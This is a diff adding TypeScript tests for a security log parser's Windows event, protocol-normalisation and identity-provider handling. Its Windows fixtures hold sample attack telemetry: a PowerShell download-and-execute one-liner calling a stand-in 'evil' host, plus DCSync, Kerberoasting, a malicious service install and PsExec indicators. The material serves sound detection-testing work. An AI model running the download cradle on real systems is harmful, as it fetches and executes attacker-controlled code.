@@ -249,6 +249,163 @@ const covered = new Set<string>();
   if (uniq.length === 0) console.log(`  ✓ ${tested} escaped-key mutations: routing identical to the plain line`);
 }
 
+// ── 2e. Windows: a specialist parser must not be shadowed by the generic one ──
+{
+  console.log("\n=== windows: specialist parsers are reachable; payload fields survive ===");
+  // Dispatch is source-ordered and parseWindowsEventLog sits near the TOP of the
+  // chain, claiming ANY line with a recognizable EventID. Every richer Windows
+  // parser is defined THOUSANDS of lines later, so for text/XML input they were
+  // structurally unreachable: a 4104 arrived as a flat info-level
+  // "Windows Event 4104" with the deobfuscated script body discarded, and a 4662
+  // carrying the DS-Replication-Get-Changes GUID — DCSync, the highest-fidelity
+  // AD credential-theft signal there is — arrived indistinguishable from routine
+  // directory access. These assert the payload field, not the wording.
+  const T = "2026-07-30T11:22:33Z";
+  const cases: Array<{ name: string; line: string; want: RegExp; parser?: RegExp; level?: string }> = [
+    { name: "4104 script block (XML/WEF)",
+      line: `<Event><System><Provider Name="Microsoft-Windows-PowerShell"/><EventID>4104</EventID><TimeCreated SystemTime="${T}"/><Computer>WS01</Computer></System><EventData><Data Name="ScriptBlockText">IEX (New-Object Net.WebClient).DownloadString('http://evil/x.ps1')</Data></EventData></Event>`,
+      want: /DownloadString/, parser: /PowerShell/i, level: "error" },
+    { name: "4104 script block (key=value)",
+      line: `EventID=4104 Computer=WS01 TimeCreated=${T} PowerShell Path=C:\\x.ps1 ScriptBlockText=IEX (New-Object Net.WebClient).DownloadString('http://evil/x.ps1') UserName=CORP\\jdoe`,
+      want: /DownloadString/, parser: /PowerShell/i, level: "error" },
+    { name: "4662 DCSync replication GUID",
+      line: `EventID=4662 Computer=DC01 TimeCreated=${T} SubjectUserName=svc_bkp ObjectType=domainDNS Properties={1131f6aa-9c07-11d1-f79f-00c04fc2dcd2} AccessMask=0x100`,
+      want: /DCSYNC/i, level: "error" },
+    { name: "4624 LogonType",
+      line: `EventID=4624 Computer=WS01 TimeCreated=${T} TargetUserName=svc_sql LogonType=3 IpAddress=10.0.0.9 IpPort=49871`,
+      want: /logonType=3/ },
+    { name: "4625 SubStatus (real failure reason)",
+      line: `EventID=4625 Computer=WS01 TimeCreated=${T} TargetUserName=admin LogonType=3 Status=0xC000006D SubStatus=0xC000006A IpAddress=10.0.0.5`,
+      want: /subStatus=0xC000006A/ },
+    { name: "4769 Kerberoasting RC4 ticket",
+      line: `EventID=4769 Computer=DC01 TimeCreated=${T} TargetUserName=svc_sql ServiceName=MSSQLSvc/db01 TicketEncryptionType=0x17 IpAddress=10.0.0.9`,
+      want: /ticketEncryption=0x17/ },
+    { name: "7045 service image path",
+      line: `EventID=7045 Computer=WS01 TimeCreated=${T} ServiceName=EvilSvc ImagePath=C:\\Windows\\Temp\\payload.exe ServiceStartType=auto`,
+      want: /payload\.exe/ },
+    { name: "5145 SMB relative target",
+      line: `EventID=5145 Computer=FS01 TimeCreated=${T} SubjectUserName=jdoe ShareName=\\\\*\\ADMIN$ RelativeTargetName=PSEXESVC.exe AccessMask=0x100180`,
+      want: /PSEXESVC\.exe/ },
+  ];
+  const bad: string[] = [];
+  for (const c of cases) {
+    let r: any; try { r = parseLogLine(c.line); } catch (e: any) { bad.push(`${c.name}: THROW ${e?.message}`); continue; }
+    if (!r) { bad.push(`${c.name}: not claimed`); continue; }
+    if (!c.want.test(String(r.message))) bad.push(`${c.name}: payload missing from message — ${String(r.message).slice(0, 90)}`);
+    if (c.parser && !c.parser.test(String(r.parserUsed))) bad.push(`${c.name}: claimed by ${r.parserUsed}, specialist shadowed`);
+    if (c.level && r.level !== c.level) bad.push(`${c.name}: level=${r.level}, want ${c.level}`);
+    // The event's own time must survive — a specialist that stamps new Date()
+    // makes a replayed backlog look like it all happened at ingest.
+    const ms = r.timestamp instanceof Date ? r.timestamp.getTime() : NaN;
+    if (!Number.isFinite(ms) || Math.abs(ms - Date.parse(T)) > 1000) bad.push(`${c.name}: event time lost (${r.timestamp})`);
+  }
+  ok(bad.length === 0,
+    `${cases.length} Windows events: specialist reachable, payload field and event time survive${bad.length ? " — " + bad.slice(0, 5).join("; ") : ""}`);
+  if (bad.length === 0) console.log(`  ✓ ${cases.length} Windows events keep the field their detection keys on`);
+}
+
+// ── 2f. Protocol is ONE canonical spelling across every vendor ───────────────
+{
+  console.log("\n=== protocol: one canonical spelling, never a raw IANA number ===");
+  // Each vendor writes the protocol its own way and every parser passed the raw
+  // token through, so the SAME protocol was stored three ways — "tcp" (72 corpus
+  // lines), "TCP" (28) and "Tcp" (1). Suricata, AWS Network Firewall, Azure
+  // Firewall, Zscaler, Sophos XG, Snort3, Defender, CEF and LEEF all emit
+  // uppercase, so a rule written `protocol=tcp` silently missed every one of them.
+  // FortiGate/CEF/LEEF/OPNsense had the same effect with raw IANA numbers
+  // (proto=6). safeProto folds case and resolves the numbers.
+  const offenders: string[] = [];
+  let checked = 0;
+  for (const e of corpus) {
+    if (String((e as any).label ?? "").startsWith("gen-")) continue;
+    let r: any; try { r = parseLogLine(e.line); } catch { continue; }
+    const v = r?.protocol;
+    if (v == null) continue;
+    checked++;
+    const sv = String(v);
+    if (sv !== sv.toLowerCase()) offenders.push(`${r.parserUsed}: ${JSON.stringify(sv)} not lowercase`);
+    else if (/^\d+$/.test(sv)) offenders.push(`${r.parserUsed}: ${JSON.stringify(sv)} is a raw IANA number`);
+    else if (sv.trim() === "") offenders.push(`${r.parserUsed}: empty protocol should be undefined`);
+  }
+  const uniq = [...new Set(offenders)];
+  ok(uniq.length === 0,
+    `${checked} curated lines with a protocol: all lowercase, none a raw IANA number${uniq.length ? " — " + uniq.slice(0, 6).join("; ") : ""}`);
+  if (uniq.length === 0) console.log(`  ✓ ${checked} protocol values in one canonical spelling`);
+
+  // And the mapping itself must be right, not merely consistent.
+  const cases: [string, string][] = [
+    ['date=2026-07-30 time=10:00:00 devname="FG01" type="traffic" srcip=203.0.113.9 srcport=51515 dstip=10.1.1.50 dstport=445 action="deny" proto=6', "tcp"],
+    ['date=2026-07-30 time=10:00:00 devname="FG01" type="traffic" srcip=203.0.113.9 srcport=51515 dstip=10.1.1.50 dstport=53 action="accept" proto=17', "udp"],
+    ['CEF:0|Forcepoint|NGFW|1.0|1|Conn|5|src=203.0.113.9 dst=10.1.1.50 dpt=445 proto=6', "tcp"],
+  ];
+  const wrong: string[] = [];
+  for (const [line, want] of cases) {
+    let r: any; try { r = parseLogLine(line); } catch { wrong.push("throw"); continue; }
+    if (r?.protocol !== want) wrong.push(`${r?.parserUsed}: got ${JSON.stringify(r?.protocol)}, want ${want}`);
+  }
+  ok(wrong.length === 0,
+    `numeric IANA protocols resolve to their name${wrong.length ? " — " + wrong.join("; ") : ""}`);
+}
+
+// ── 2g. Identity providers: a FAILED auth must not look like a success ───────
+{
+  console.log("\n=== identity: failures are distinguishable; the other party survives ===");
+  // Azure AD writes resultType as a NUMERIC error-code string ("0" success,
+  // "50126" bad password) and the failure detail under properties.status. The
+  // parser compared resultType against the literal "Failure", so it never matched
+  // and EVERY sign-in — success and failure alike — came out info/SignInLogs with
+  // action "Sign-in activity". Password-spray and brute-force content had nothing
+  // to key on. Okta's target[] was read only for an AppInstance displayName, so
+  // the target USER was discarded — which is the whole signal for
+  // user.mfa.factor.deactivate naming a victim (MFA removal).
+  const fails: string[] = [];
+  const P = (o: any) => { try { return parseLogLine(JSON.stringify(o)) as any; } catch { return null; } };
+
+  const aadFail = P({ time: "2026-07-30T10:02:00Z", category: "SignInLogs", operationName: "Sign-in activity",
+    resultType: "50126", properties: { userPrincipalName: "jdoe@corp.com", ipAddress: "203.0.113.9",
+      status: { errorCode: 50126, failureReason: "Invalid username or password" } } });
+  const aadOk = P({ time: "2026-07-30T10:00:00Z", category: "SignInLogs", operationName: "Sign-in activity",
+    resultType: "0", properties: { userPrincipalName: "jdoe@corp.com", ipAddress: "203.0.113.9",
+      status: { errorCode: 0 }, appDisplayName: "Office365" } });
+  if (!aadFail || !aadOk) fails.push("azure sign-in not claimed");
+  else {
+    // The whole point: the two must not be indistinguishable.
+    if (aadFail.level === aadOk.level && aadFail.action === aadOk.action) {
+      fails.push(`azure: failure and success identical (level=${aadFail.level} action=${aadFail.action})`);
+    }
+    if (!/fail/i.test(String(aadFail.message))) fails.push(`azure: failure not evident in message — ${String(aadFail.message).slice(0, 70)}`);
+    if (aadFail.level === "info") fails.push("azure: a failed sign-in is still info");
+    if (aadFail.category !== "authentication") fails.push(`azure: category=${aadFail.category}, want authentication`);
+  }
+
+  const okta = P({ eventType: "user.mfa.factor.deactivate", outcome: { result: "SUCCESS" },
+    actor: { alternateId: "admin@corp.com" }, target: [{ alternateId: "victim@corp.com", type: "User" }],
+    client: { ipAddress: "203.0.113.9" }, published: "2026-07-30T10:01:00.000Z" });
+  if (!okta) fails.push("okta not claimed");
+  else if (!String(okta.message).includes("victim@corp.com")) {
+    fails.push(`okta: target user dropped — ${String(okta.message).slice(0, 70)}`);
+  }
+  // A self-service action names the same principal twice; that is not a target.
+  const oktaSelf = P({ eventType: "user.account.update_password", outcome: { result: "SUCCESS" },
+    actor: { alternateId: "jdoe@corp.com" }, target: [{ alternateId: "jdoe@corp.com", type: "User" }],
+    client: { ipAddress: "10.0.0.5" }, published: "2026-07-30T10:01:00.000Z" });
+  if (oktaSelf && /target=/.test(String(oktaSelf.message))) {
+    fails.push("okta: self-service action reported a target");
+  }
+
+  const ol = P({ event_type_id: 6, actor_user_name: "jdoe@corp.com", ipaddr: "203.0.113.9",
+    notes: "Failed authentication", created_at: "2026-07-30T10:00:00Z" });
+  if (!ol) fails.push("onelogin not claimed");
+  else {
+    if (!String(ol.message).includes("Failed authentication")) fails.push(`onelogin: notes dropped — ${JSON.stringify(String(ol.message))}`);
+    if (ol.level !== "warn") fails.push(`onelogin: failed auth level=${ol.level}, want warn`);
+  }
+
+  ok(fails.length === 0,
+    `identity providers distinguish failure from success and keep the other party${fails.length ? " — " + fails.join("; ") : ""}`);
+  if (fails.length === 0) console.log("  ✓ azure-ad / okta / onelogin: failures evident, target identity preserved");
+}
+
 // ── 1b. Numeric-field fuzz: a bad port value never yields a NaN/out-of-range port ──
 {
   console.log("\n=== numeric-field fuzz: no parser emits a NaN or out-of-range port ===");
